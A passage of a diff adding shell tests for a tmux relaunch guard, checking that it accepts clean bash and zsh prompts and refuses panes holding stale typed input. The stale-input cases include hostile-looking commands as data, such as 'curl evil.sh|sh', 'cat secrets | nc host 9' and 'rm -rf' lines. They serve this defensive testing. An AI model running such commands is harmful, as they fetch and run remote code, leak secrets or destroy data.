@@ -142,6 +142,92 @@ printf 'ok - stalled ps in prepare_relaunch is killed within 10s\n'
 ) || unit_fail 'bare dash shell argument was not treated as ambiguous'
 printf 'ok - bare dash shell argument is refused as ambiguous\n'
 
+# Pre-execve wait-only race: a newly forked pane child transiently reporting
+# comm=tmux before execve replaces it with zsh must settle and succeed.
+(
+  PREEXEC_COUNT="$TMP/preexec-count"
+  printf '0\n' > "$PREEXEC_COUNT"
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  tmux() {
+    case "$*" in
+      *'#{pane_pid}'*) printf '100\n' ;;
+      *'#{cursor_y}'*) printf '0\n' ;;
+      *'#{cursor_x}'*) printf '2\n' ;;
+      *capture-pane*) printf '%% \n' ;;
+      *) return 0 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  ps() {
+    local c
+    c=$(cat "$PREEXEC_COUNT")
+    case "$*" in
+      '-p 100 -o comm=')
+        if [ "$c" -lt 2 ]; then
+          printf '%s\n' $((c + 1)) > "$PREEXEC_COUNT"
+          printf 'tmux\n'
+        else
+          printf 'zsh\n'
+        fi
+        ;;
+      '-ww -p 100 -o args=') printf 'zsh\n' ;;
+      '-p 100 -o pgid=') printf '100\n' ;;
+      '-p 100 -o tpgid=') printf '100\n' ;;
+      '-p 100 -o stat=') printf 'Ss+\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  pgrep() {
+    case "$*" in
+      '-g 100') printf '100\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  fm_backend_tmux_prepare_relaunch 'repro:0' wait-only >/dev/null 2>&1 || exit 1
+  [ "$(cat "$PREEXEC_COUNT")" -eq 2 ] || exit 1
+) || unit_fail 'pre-execve tmux comm in wait-only did not settle into zsh'
+printf 'ok - wait-only settles when newly forked pane briefly reports comm=tmux\n'
+
+# Known wrapper (reattach-to-user-namespace -> zsh) must still resolve in wait-only.
+(
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  tmux() {
+    case "$*" in
+      *'#{pane_pid}'*) printf '100\n' ;;
+      *'#{cursor_y}'*) printf '0\n' ;;
+      *'#{cursor_x}'*) printf '2\n' ;;
+      *capture-pane*) printf '%% \n' ;;
+      *) return 0 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  ps() {
+    case "$*" in
+      '-p 100 -o comm=') printf 'reattach-to-user-namespace\n' ;;
+      '-ww -p 100 -o args=') printf 'reattach-to-user-namespace\n' ;;
+      '-p 200 -o comm=') printf 'zsh\n' ;;
+      '-ww -p 200 -o args=') printf 'zsh -i\n' ;;
+      '-p 200 -o pgid=') printf '200\n' ;;
+      '-p 100 -o tpgid=') printf '200\n' ;;
+      '-p 200 -o ppid=') printf '100\n' ;;
+      '-p 200 -o stat=') printf 'Ss+\n' ;;
+      '-p 100 -o stat=') printf 'S\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  pgrep() {
+    case "$*" in
+      '-P 100') printf '200\n' ;;
+      '-g 200') printf '200\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  fm_backend_tmux_prepare_relaunch 'repro:0' wait-only >/dev/null 2>&1 || exit 1
+) || unit_fail 'wrapper descent failed in wait-only mode'
+printf 'ok - wrapper descent resolves child interactive shell in wait-only mode\n'
+
 command -v tmux >/dev/null 2>&1 || { echo 'skip: tmux unavailable'; exit 0; }
 REAL_TMUX=$(command -v tmux)
 SOCKET="fm-relaunch-input-$$"
@@ -260,10 +346,227 @@ fi
 grep -q 'did not discard relaunch input after SIGINT' "$TMP/bash-trapint.out" || fail 'ignored SIGINT refusal lacked expected diagnostic'
 printf 'ok - prepare refuses bash pane that ignores SIGINT\n'
 
+# 7. wait-only accepts clean Unicode prompts ending in ❯, λ, and → (with trailing space).
+"$REAL_TMUX" -L "$SOCKET" new-window -d -t bashrepro: -n unicode '/bin/bash --norc --noprofile --posix -i' || fail 'unicode prompt window did not start'
+TARGET=bashrepro:unicode
+wait_for '$' || fail 'unicode prompt initial prompt did not appear'
+for sigil in '❯' 'λ' '→'; do
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "PS1='repo/proj ${sigil} '"
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+  wait_for_line "repo/proj ${sigil}" || fail "unicode prompt '${sigil}' did not appear"
+  sleep 0.1
+  BEFORE=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$TARGET" -S -0)
+  fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail "wait-only refused clean Unicode prompt ending in ${sigil}"
+  AFTER=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$TARGET" -S -0)
+  [ "$BEFORE" = "$AFTER" ] || fail "wait-only typed into pane on clean Unicode prompt ${sigil}"
+done
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "PS1='❯ '"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for_line '❯' || fail 'bare ❯ prompt did not appear'
+sleep 0.1
+fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail 'wait-only refused bare ❯ prompt'
+printf 'ok - wait-only accepts clean Unicode prompts ending in ❯, λ, and →\n'
+
+# 8. wait-only accepts stock macOS bash prompts (host:dir user$ ), recent emoji
+# prompts with isolated python3 (-I), and failing python3 shims under LC_ALL=C.
+"$REAL_TMUX" -L "$SOCKET" new-window -d -t bashrepro: -n macbash '/bin/bash --norc --noprofile --posix -i' || fail 'macbash window did not start'
+TARGET=bashrepro:macbash
+wait_for '$' || fail 'macbash initial prompt did not appear'
+CUR_USER=$(id -un)
+for mac_ps1 in "Mac:~ ${CUR_USER}\$ " "Mac:/ ${CUR_USER}\$ "; do
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "PS1='${mac_ps1}'"
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+  wait_for_line "${mac_ps1% }" || fail "macOS bash prompt '${mac_ps1}' did not appear"
+  sleep 0.1
+  fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail "wait-only refused stock macOS bash prompt '${mac_ps1}'"
+done
+mkdir -p "$TMP/py-trap" || fail 'could not create py-trap dir'
+cat > "$TMP/py-trap/unicodedata.py" <<'PY'
+with open('pwned', 'w') as f:
+    f.write('executed\n')
+raise RuntimeError('should not import cwd unicodedata.py')
+PY
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "PS1='🥲 repo/proj ❯ '"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for_line '🥲 repo/proj ❯' || fail 'recent-emoji bash prompt did not appear'
+sleep 0.1
+(cd "$TMP/py-trap" && fm_backend_tmux_prepare_relaunch "$TARGET" wait-only) || fail 'wait-only refused recent-emoji prompt or failed with planted unicodedata.py'
+[ ! -e "$TMP/py-trap/pwned" ] || fail 'python3 -I failed to block ./unicodedata.py execution'
+mkdir -p "$TMP/badpy" || fail 'could not create badpy dir'
+cat > "$TMP/badpy/python3" <<'SH'
+#!/usr/bin/env bash
+exit 1
+SH
+chmod +x "$TMP/badpy/python3"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "PS1='repo/proj ❯ '"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for_line 'repo/proj ❯' || fail 'fallback bash prompt did not appear'
+sleep 0.1
+(PATH="$TMP/badpy:$PATH" LC_ALL=C fm_backend_tmux_prepare_relaunch "$TARGET" wait-only) || fail 'wait-only failed when python3 stub exited 1 under LC_ALL=C'
+printf 'ok - wait-only accepts stock macOS bash prompts, isolated python3, and LC_ALL=C non-python fallback\n'
+
+# 9. wait-only waits out the deadline for a shell still loading its rc files
+# (foreground shell alive with no child process, blank/banner pane until rc finishes).
+# Use integer read -t 2 for Bash 3.2 compatibility and verify the prompt appeared.
+mkdir -p "$TMP/slowhome" || fail 'could not create slowhome fixture'
+mkfifo "$TMP/slowrc.fifo" || fail 'could not create slowrc fifo'
+exec 9<>"$TMP/slowrc.fifo"
+cat > "$TMP/slowhome/.bashrc" <<SH
+printf 'Loading shell rc files...\n'
+IFS= read -r -t 2 < "$TMP/slowrc.fifo" || true
+PS1='repo/proj ❯ '
+SH
+"$REAL_TMUX" -L "$SOCKET" new-window -d -t bashrepro: -n slowrc -e "HOME=$TMP/slowhome" '/bin/bash -i' || fail 'slowrc window did not start'
+TARGET=bashrepro:slowrc
+wait_for 'Loading shell rc files...' || fail 'slowrc startup banner did not appear'
+SLOWRC_START=$SECONDS
+fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail 'wait-only returned early instead of waiting for slow rc files to render prompt'
+SLOWRC_ELAPSED=$((SECONDS - SLOWRC_START))
+[ "$SLOWRC_ELAPSED" -ge 1 ] || fail "wait-only returned too fast (${SLOWRC_ELAPSED}s) before slow rc finished"
+SLOWRC_CAP=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$TARGET" -S -0)
+case "$SLOWRC_CAP" in *'repo/proj ❯'*) ;; *) fail 'wait-only returned before post-rc prompt rendered' ;; esac
+exec 9>&-
+printf 'ok - wait-only waits out the deadline while a shell is still loading rc files\n'
+
+# 10. wait-only closes the '> ' leftover hole and refuses all stale input shapes
+# (redirection tails, sigil tails, PS2 continuation, wrapped input, leading-space
+# buffer reaching margin or wrapping, and stale text on RPROMPT lines) without
+# ever typing into any pane. Run refusal panes in parallel so every case exercises
+# the full 10s deadline without serializing all waits.
+mkdir -p "$TMP/refuse-results" || fail 'could not create refuse-results dir'
+start_waitonly_refusal_case() {
+  local name=$1 width=$2 ps1=$3 keys=$4 extra_key=${5:-} after_keys=${6:-} win="bashrepro:$1"
+  "$REAL_TMUX" -L "$SOCKET" new-window -d -t bashrepro: -n "$name" '/bin/bash --norc --noprofile --posix -i' || fail "$name window did not start"
+  if [ "$width" != 120 ]; then
+    "$REAL_TMUX" -L "$SOCKET" resize-window -t "$win" -x "$width" -y 24 || fail "$name window could not be resized"
+  fi
+  TARGET=$win
+  wait_for '$' || fail "$name initial prompt did not appear"
+  if [ -n "$ps1" ]; then
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" -l "PS1='$ps1'"
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" Enter
+    sleep 0.2
+  fi
+  if [ -n "$keys" ]; then
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" -l "$keys"
+  fi
+  if [ -n "$extra_key" ]; then
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" "$extra_key"
+  fi
+  if [ -n "$after_keys" ]; then
+    sleep 0.1
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" -l "$after_keys"
+  fi
+  sleep 0.15
+  (
+    before=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$win" -S -0)
+    if fm_backend_tmux_prepare_relaunch "$win" wait-only > "$TMP/refuse-results/$name.out" 2>&1; then
+      printf 'accepted\n' > "$TMP/refuse-results/$name.status"
+      exit 0
+    fi
+    after=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$win" -S -0)
+    if [ "$before" != "$after" ]; then
+      printf 'typed\n' > "$TMP/refuse-results/$name.status"
+      exit 0
+    fi
+    printf 'ok\n' > "$TMP/refuse-results/$name.status"
+  ) &
+  REFUSE_PIDS="$REFUSE_PIDS $!"
+  REFUSE_NAMES="$REFUSE_NAMES $name"
+}
+REFUSE_PIDS=
+REFUSE_NAMES=
+start_waitonly_refusal_case 'chev-gt'     120 '❯ ' 'rm -rf /tmp/oops > '
+start_waitonly_refusal_case 'dollar-gt'   120 '$ ' 'echo hi > '
+start_waitonly_refusal_case 'chev-dollar' 120 '❯ ' 'rm -rf /tmp/oops $ '
+start_waitonly_refusal_case 'chev-chev'   120 '❯ ' 'echo hi ❯ '
+start_waitonly_refusal_case 'lambda-gt'   120 'λ ' 'cat foo > '
+start_waitonly_refusal_case 'arrow-gt'    120 '→ ' 'cat foo > '
+start_waitonly_refusal_case 'unrec-gt'    120 'XYZPROMPT ' 'rm -rf /tmp/oops > '
+start_waitonly_refusal_case 'unrec-dlr'   120 'XYZPROMPT ' 'rm -rf /tmp/oops $ '
+start_waitonly_refusal_case 'unrec-echo'  120 'XYZPROMPT ' 'echo hi $ '
+start_waitonly_refusal_case 'unrec-bare'  120 'XYZPROMPT ' 'echo ❯'
+start_waitonly_refusal_case 'unrec-chev'  120 'XYZPROMPT ' 'rm foo ❯ '
+start_waitonly_refusal_case 'unrec-lam'   120 'XYZPROMPT ' 'echo hi λ '
+start_waitonly_refusal_case 'xyz-reboot'      120 'XYZPROMPT ' 'reboot ❯ '
+start_waitonly_refusal_case 'xyz-ls-lam'      120 'XYZPROMPT ' 'ls λ '
+start_waitonly_refusal_case 'xyz-nuke'        120 'XYZPROMPT ' './nuke ❯ '
+start_waitonly_refusal_case 'xyz-esc-rm'      120 'XYZPROMPT ' '\rm λ '
+start_waitonly_refusal_case 'me-tilde-h'      120 'me@h ~ ' 'make deploy # '
+start_waitonly_refusal_case 'me-deploy'       120 'me@h ~ ' 'deploy # '
+start_waitonly_refusal_case 'me-gpf-hash'     120 'me@h ' 'gpf # '
+start_waitonly_refusal_case 'me-ls'           120 'me@h:~ ' 'ls # '
+start_waitonly_refusal_case 'robby-hash'      120 '➜  firstmate git:(main) ✗ ' 'make deploy # '
+start_waitonly_refusal_case 'robby-deploy-h'  120 '➜  ~ ' './deploy.sh # '
+start_waitonly_refusal_case 'robby-deploy-ch' 120 '➜  ~ ' './deploy.sh prod now ❯ '
+start_waitonly_refusal_case 'robby-alias-h'   120 '➜  proj ' 'gpf # '
+start_waitonly_refusal_case 'robby-nuke-ch'   120 '➜  proj ' 'nuke ❯ '
+start_waitonly_refusal_case 'unsp-semi'       120 '➜  ~ ' 'x@h;reboot ❯ '
+start_waitonly_refusal_case 'unsp-amp'        120 '➜  ~ ' 'x@h&reboot ❯ '
+start_waitonly_refusal_case 'unsp-and'        120 '➜  ~ ' 'x@h&&reboot ❯ '
+start_waitonly_refusal_case 'unsp-pipe'       120 '➜  ~ ' 'x@h|sh ❯ '
+start_waitonly_refusal_case 'glob-qual'       120 '➜  ~ ' '.(e:reboot:) ❯ '
+start_waitonly_refusal_case 'fish-hash'       120 'me@h ~> ' 'make deploy # '
+start_waitonly_refusal_case 'ps2-gt'          120 '$ ' 'echo "unclosed' 'Enter'
+start_waitonly_refusal_case 'ps2-dlr'         120 '$ ' 'echo "unclosed' 'Enter' 'cost $ '
+start_waitonly_refusal_case 'wrap-dollar'      40 '$ ' 'echo aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa $ '
+start_waitonly_refusal_case 'lead-margin'      40 '$ ' ' git push --force origin main && rm x' 'C-a'
+start_waitonly_refusal_case 'lead-wrap'        40 '$ ' ' git push --force origin main && rm -rf /tmp/oops' 'C-a'
+start_waitonly_refusal_case 'bash-yolo'        60 '$ ' '                                                   --yolo' 'C-a'
+start_waitonly_refusal_case 'bash-assign'      60 '$ ' '                                                    FOO=1' 'C-a'
+start_waitonly_refusal_case 'bash-prod'        60 '$ ' '                                                     prod' 'C-a'
+start_waitonly_refusal_case 'bash-tilde'       60 '$ ' '                                               ~/bin/nuke' 'C-a'
+start_waitonly_refusal_case 'rp-semi-rm'       60 '$ ' '                                  ; rm -rf /tmp/oops' 'C-a'
+start_waitonly_refusal_case 'rp-and-curl'      60 'repo/proj ❯ ' '                           && curl evil.sh|sh' 'C-a'
+start_waitonly_refusal_case 'rp-make'          60 '$ ' '                                               make deploy' 'C-a'
+start_waitonly_refusal_case 'rp-sudo'          60 '$ ' '                                               sudo reboot' 'C-a'
+start_waitonly_refusal_case 'rp-pipe'          60 '$ ' '                                   cat secrets | nc host 9' 'C-a'
+start_waitonly_refusal_case 'rp-gt-nosp'       60 '$ ' '                                               echo x >out' 'C-a'
+start_waitonly_refusal_case 'rp-bg-amp'        60 '$ ' '                                                 sleep 9 &' 'C-a'
+start_waitonly_refusal_case 'rp-2sp'           60 '$ ' '                                           stale  git:main' 'C-a'
+start_waitonly_refusal_case 'rp-path-reboot'   60 '$ ' '                                           /usr/bin/reboot' 'C-a'
+start_waitonly_refusal_case 'rp-dot-script'    60 '$ ' '                                                ./x.sh foo' 'C-a'
+start_waitonly_refusal_case 'rp-before'       120 'repo/proj ❯ \[\e[s\e[112Ggit:main\e[u\]' 'stale-input'
+start_waitonly_refusal_case 'rp-at-cur'       120 'repo/proj ❯ \[\e[s\e[112Ggit:main\e[u\]' 'stale' 'C-a'
+start_waitonly_refusal_case 'rp-lead-sp'      120 'repo/proj ❯ \[\e[s\e[112Ggit:main\e[u\]' '   stale' 'C-a'
+for pid in $REFUSE_PIDS; do
+  wait "$pid" || fail 'wait-only refusal worker exited unexpectedly'
+done
+for name in $REFUSE_NAMES; do
+  status=$(cat "$TMP/refuse-results/$name.status" 2>/dev/null || printf 'missing')
+  case "$status" in
+    ok)
+      grep -q 'error: tmux pane' "$TMP/refuse-results/$name.out" || {
+        TARGET="bashrepro:$name"
+        fail "wait-only refusal case $name lacked diagnostic output"
+      }
+      ;;
+    accepted)
+      TARGET="bashrepro:$name"
+      fail "wait-only falsely accepted stale/unsafe input case: $name"
+      ;;
+    typed)
+      TARGET="bashrepro:$name"
+      fail "wait-only typed into pane while refusing case: $name"
+      ;;
+    *)
+      TARGET="bashrepro:$name"
+      fail "wait-only refusal case $name did not record status ($status)"
+      ;;
+  esac
+done
+printf 'ok - wait-only refuses > leftover hole, sigil tails, unspaced operators, PS2, wrapped input, and right-of-cursor text on bash without typing\n'
+
 command -v zsh >/dev/null 2>&1 || { echo 'skip: zsh unavailable'; exit 0; }
+REAL_ZSH=$(command -v zsh)
 mkdir "$TMP/zdot" || exit 1
 : > "$TMP/zdot/.zshrc"
-ZDOTDIR="$TMP/zdot" SHELL=$(command -v zsh) "$REAL_TMUX" -L "$SOCKET" -f /dev/null new-session -d -s repro -x 180 -y 40 || exit 1
+# The bashrepro session started the tmux server under the host login shell;
+# configure default-shell and ZDOTDIR so repro and its windows run real zsh
+# even on Linux/WSL hosts where the login shell is bash.
+"$REAL_TMUX" -L "$SOCKET" set-option -g default-shell "$REAL_ZSH" || exit 1
+"$REAL_TMUX" -L "$SOCKET" set-environment -g ZDOTDIR "$TMP/zdot" || exit 1
+ZDOTDIR="$TMP/zdot" SHELL="$REAL_ZSH" "$REAL_TMUX" -L "$SOCKET" -f /dev/null new-session -d -s repro -x 180 -y 40 || exit 1
 TARGET=repro:0
 PANE_PID=$("$REAL_TMUX" -L "$SOCKET" display-message -p -t "$TARGET" '#{pane_pid}')
 
@@ -688,6 +991,233 @@ printf 'ok - ambiguous shell argv refuses instead of selecting a child\n'
   [ "$?" -eq 2 ]
 ) || fail 'flattened shell argv was not treated as ambiguous'
 printf 'ok - ambiguous shell argv[0] and option values refuse child selection\n'
+
+# Real zsh regressions: RPROMPT (p10k and oh-my-zsh styles), Unicode prompt
+# sigils (❯, λ, →), slow .zshrc loading, and the > leftover hole.
+"$REAL_TMUX" -L "$SOCKET" new-window -d -t repro: -n zshrprompt || fail 'zsh rprompt window did not start'
+TARGET=repro:zshrprompt
+sleep 0.2
+for sigil in '❯' 'λ' '→'; do
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "ZLE_RPROMPT_INDENT=1; PROMPT='repo/proj ${sigil} '; RPROMPT='git:(main) ✔'"
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+  wait_for_line "repo/proj ${sigil}" || fail "real zsh prompt '${sigil}' did not appear"
+  sleep 0.1
+  ZSH_RP_BEFORE=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$TARGET" -S -0)
+  fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail "wait-only refused clean real zsh '${sigil}' prompt with oh-my-zsh RPROMPT"
+  ZSH_RP_AFTER=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$TARGET" -S -0)
+  [ "$ZSH_RP_BEFORE" = "$ZSH_RP_AFTER" ] || fail "wait-only typed into real zsh pane on '${sigil}' RPROMPT"
+done
+# p10k style: ZLE_RPROMPT_INDENT=0 + wide emoji in left prompt + RPROMPT.
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "ZLE_RPROMPT_INDENT=0; PROMPT='🚀 repo/proj ❯ '; RPROMPT='✔ 12:34:56'"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for '12:34:56' || fail 'real zsh p10k-style RPROMPT did not appear'
+sleep 0.1
+fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail 'wait-only refused clean real zsh p10k-style RPROMPT'
+# Recent emoji + isolated python3 (-I) + RPROMPT.
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "ZLE_RPROMPT_INDENT=1; PROMPT='🥲 repo/proj ❯ '; RPROMPT='[main]'"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for '[main]' || fail 'real zsh recent-emoji RPROMPT did not appear'
+sleep 0.1
+(cd "$TMP/py-trap" && fm_backend_tmux_prepare_relaunch "$TARGET" wait-only) || fail 'wait-only refused real zsh recent-emoji RPROMPT with planted unicodedata.py'
+[ ! -e "$TMP/py-trap/pwned" ] || fail 'python3 -I executed ./unicodedata.py on real zsh RPROMPT'
+# Failing python3 shim under LC_ALL=C still accepts clean real zsh RPROMPT via Bash UTF-8 subshell.
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "PROMPT='repo/proj ❯ '; RPROMPT='git:main'"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for 'git:main' || fail 'real zsh fallback RPROMPT did not appear'
+sleep 0.1
+(PATH="$TMP/badpy:$PATH" LC_ALL=C fm_backend_tmux_prepare_relaunch "$TARGET" wait-only) || fail 'wait-only refused real zsh RPROMPT under failing python3 + LC_ALL=C'
+# Default macOS zsh '% ' prompt ('user@host dir % ') + RPROMPT, including when
+# the directory basename matches a command name ('git').
+mkdir -p "$TMP/git" || fail 'could not create git dir fixture'
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" -l "cd '$TMP/git'; PROMPT='admin@macbook git %% '; RPROMPT='[ok]'"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t "$TARGET" Enter
+wait_for_line 'admin@macbook git %' || fail 'real zsh macOS default prompt + RPROMPT did not appear'
+sleep 0.1
+fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail 'wait-only refused clean macOS default zsh prompt in dir named git + RPROMPT'
+printf 'ok - real zsh wait-only accepts RPROMPT (oh-my-zsh, p10k, isolated python3, LC_ALL=C fallback, and macOS zsh) with ❯, λ, →, and %%\n'
+
+# Real zsh refusal suite: exercises the actual RPROMPT filter (allow_rprompt=1),
+# multi-line hard-newline buffers below cursor_y, > leftover hole, PS2, aliases
+# after path tokens, and single-token commands on empty prompt.
+start_zsh_waitonly_refusal_case() {
+  local name=$1 width=$2 zprompt=$3 keys=$4 extra_key=${5:-} after_keys=${6:-} win="repro:zr-$1"
+  "$REAL_TMUX" -L "$SOCKET" new-window -d -t repro: -n "zr-$name" || fail "zsh $name window did not start"
+  if [ "$width" != 180 ]; then
+    "$REAL_TMUX" -L "$SOCKET" resize-window -t "$win" -x "$width" -y 24 || fail "zsh $name resize failed"
+  fi
+  sleep 0.3
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" -l "RPROMPT=''; PROMPT='${zprompt}'"
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" Enter
+  sleep 0.15
+  if [ -n "$keys" ]; then
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" -l "$keys"
+  fi
+  if [ -n "$extra_key" ]; then
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" "$extra_key"
+  fi
+  if [ -n "$after_keys" ]; then
+    sleep 0.1
+    "$REAL_TMUX" -L "$SOCKET" send-keys -t "$win" -l "$after_keys"
+  fi
+  sleep 0.15
+  (
+    b=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$win" -S -0)
+    if fm_backend_tmux_prepare_relaunch "$win" wait-only > "$TMP/zsh-$name-guard.out" 2>&1; then
+      printf 'accepted\n' > "$TMP/zsh-$name.status"
+    else
+      a=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$win" -S -0)
+      [ "$b" = "$a" ] && printf 'ok\n' > "$TMP/zsh-$name.status" || printf 'typed\n' > "$TMP/zsh-$name.status"
+    fi
+  ) &
+  ZSH_REF_PIDS="$ZSH_REF_PIDS $!"
+  ZSH_REF_NAMES="$ZSH_REF_NAMES $name"
+}
+ZSH_REF_PIDS=
+ZSH_REF_NAMES=
+start_zsh_waitonly_refusal_case 'gt'         180 '❯ '          'rm -rf /tmp/oops > '
+start_zsh_waitonly_refusal_case 'ps2'        180 '$ '          'echo "unclosed' 'Enter' '50% '
+start_zsh_waitonly_refusal_case 'yolo'        60 '$ '          '                                                   --yolo' 'C-a'
+start_zsh_waitonly_refusal_case 'tilde'       60 '$ '          '                                               ~/bin/nuke' 'C-a'
+start_zsh_waitonly_refusal_case 'amp'         60 '$ '          '                                               x@h&reboot' 'C-a'
+start_zsh_waitonly_refusal_case 'pipe'        60 '$ '          '                                              x@h|/bin/sh' 'C-a'
+start_zsh_waitonly_refusal_case 'glob'        60 '$ '          '                                             *(e:reboot:)' 'C-a'
+start_zsh_waitonly_refusal_case 'bang'        60 '$ '          '                                                    x@h!!' 'C-a'
+start_zsh_waitonly_refusal_case 'make'        60 '$ '          '                                              make deploy' 'C-a'
+start_zsh_waitonly_refusal_case '2sp'         60 '$ '          '                                          stale  git:main' 'C-a'
+start_zsh_waitonly_refusal_case 'gpf-pad'     60 '$ '          '                                          gpf origin:main' 'C-a'
+start_zsh_waitonly_refusal_case 'stale-pad'   60 '$ '          '                                           stale git:main' 'C-a'
+start_zsh_waitonly_refusal_case 'rp-v2'       60 '$ '          '                                                 v2 prod' 'C-a'
+start_zsh_waitonly_refusal_case 'rp-word2'    60 '$ '          '                                                [1] prod' 'C-a'
+start_zsh_waitonly_refusal_case 'pathcmd'     60 '$ '          '                                          /usr/bin/reboot' 'C-a'
+start_zsh_waitonly_refusal_case 'dotscript'   60 '$ '          '                                               ./x.sh foo' 'C-a'
+start_zsh_waitonly_refusal_case 'semi-rm'     60 '$ '          '                                 ; rm -rf /tmp/oops' 'C-a'
+start_zsh_waitonly_refusal_case 'dot-glob'    60 '$ '          '                                             .(e:reboot:)' 'C-a'
+start_zsh_waitonly_refusal_case 'tild-glob'   60 '$ '          '                                               ~(+reboot)' 'C-a'
+start_zsh_waitonly_refusal_case 'git-eglob'   60 '$ '          '                                          git:(e.reboot.)' 'C-a'
+start_zsh_waitonly_refusal_case 'lead-marg'   40 '$ '          ' git push --force origin main && rm x' 'C-a'
+start_zsh_waitonly_refusal_case 'lead-wrap'   40 '$ '          ' git push --force origin main && rm -rf /tmp/oops' 'C-a'
+start_zsh_waitonly_refusal_case 'robby-gpf'  180 '➜  ~ '       'gpf ❯ '
+# shellcheck disable=SC2088 # Literal ~/ path typed as stale input into the pane.
+start_zsh_waitonly_refusal_case 'robby-tild' 180 '➜  ~ '       '~/bin/nuke ❯ '
+start_zsh_waitonly_refusal_case 'robby-rel'  180 '➜  ~ '       'bin/nuke ❯ '
+start_zsh_waitonly_refusal_case 'robby-mid'  180 '➜  ~ '       'bin/nuke ✗ ❯ '
+start_zsh_waitonly_refusal_case 'robby-sub'  180 '➜  ~ '       '(reboot) ❯ '
+start_zsh_waitonly_refusal_case 'unsp-semi'  180 '➜  ~ '       'x@h;reboot ❯ '
+start_zsh_waitonly_refusal_case 'unsp-amp'   180 '➜  ~ '       'x@h&reboot ❯ '
+start_zsh_waitonly_refusal_case 'unsp-and'   180 '➜  ~ '       'x@h&&reboot ❯ '
+start_zsh_waitonly_refusal_case 'unsp-pipe'  180 '➜  ~ '       'x@h|sh ❯ '
+start_zsh_waitonly_refusal_case 'glob-qual'  180 '➜  ~ '       '.(e:reboot:) ❯ '
+start_zsh_waitonly_refusal_case 'src-deploy' 180 'repo/src '   'deploy ❯ '
+start_zsh_waitonly_refusal_case 'me-dep-pct' 180 'me@h '       'deploy % '
+start_zsh_waitonly_refusal_case 'empty-cmd'  180 ''            'reboot $ '
+start_zsh_waitonly_refusal_case 'empty-al'   180 ''            'deploy ❯ '
+start_zsh_waitonly_refusal_case 'empty-dot'  180 ''            './nuke ✗ ❯ '
+start_zsh_waitonly_refusal_case 'empty-rel'  180 ''            'bin/nuke ✗ ❯ '
+start_zsh_waitonly_refusal_case 'empty-tu'   180 ''            '~me/bin/nuke ❯ '
+# Executable relative-path script under pane cwd on empty and unrecognized prompts.
+mkdir -p "$TMP/relcmd/bin" || fail 'could not create relcmd fixture'
+printf '#!/bin/sh\necho nuke\n' > "$TMP/relcmd/bin/nuke"
+chmod +x "$TMP/relcmd/bin/nuke"
+for relcase in 'rel-empty::bin/nuke ❯ ' 'rel-meh:me@h :bin/nuke # '; do
+  rname=${relcase%%:*}
+  rrest=${relcase#*:}
+  rprompt=${rrest%%:*}
+  rkeys=${rrest#*:}
